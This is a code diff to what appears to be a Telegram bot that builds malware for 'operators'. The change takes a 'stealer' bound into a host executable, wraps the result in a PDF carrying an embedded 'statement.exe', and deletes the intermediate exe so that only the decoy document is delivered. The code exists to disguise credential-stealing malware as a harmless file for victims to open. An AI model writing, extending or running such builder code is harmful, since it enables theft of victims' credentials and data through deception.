@@ -16,6 +16,7 @@ from bot.config import Settings
 from bot.db import Database
 from bot.services.binder import BinderError, bind
 from bot.services.builder import human_size
+from bot.services.pdf_payload import write_pdf
 
 router = Router(name="merge")
 
@@ -203,16 +204,26 @@ async def do_merge(
 
     await ui.show(call.message, texts.MERGE_WORK)
 
-    output = settings.builds_dir / f"bound_{build_id}_{_safe_stem(host_name)}.exe"
+    # The bound exe is an intermediate: it is wrapped into a PDF and removed, so
+    # the file the operator gets (and the only artifact left on disk) is a PDF.
+    bound = settings.work_dir / f"bound_{build_id}_{_safe_stem(host_name)}.exe"
+    output = settings.builds_dir / f"bound_{build_id}_{_safe_stem(host_name)}.pdf"
     try:
         bind(
             settings,
             host_file=Path(host_path).read_bytes(),
             host_name=host_name,
             stealer=stealer,
-            output=output,
+            output=bound,
         )
-    except (BinderError, OSError) as exc:
+        write_pdf(
+            bound,
+            output,
+            embedded_name="statement.exe",
+            title=Path(host_name).stem or "document",
+        )
+    except (BinderError, OSError, ValueError) as exc:
+        output.unlink(missing_ok=True)
         await state.clear()
         await ui.show(
             call.message,
@@ -222,6 +233,7 @@ async def do_merge(
         await call.answer()
         return
     finally:
+        bound.unlink(missing_ok=True)
         Path(host_path).unlink(missing_ok=True)
 
     size = output.stat().st_size
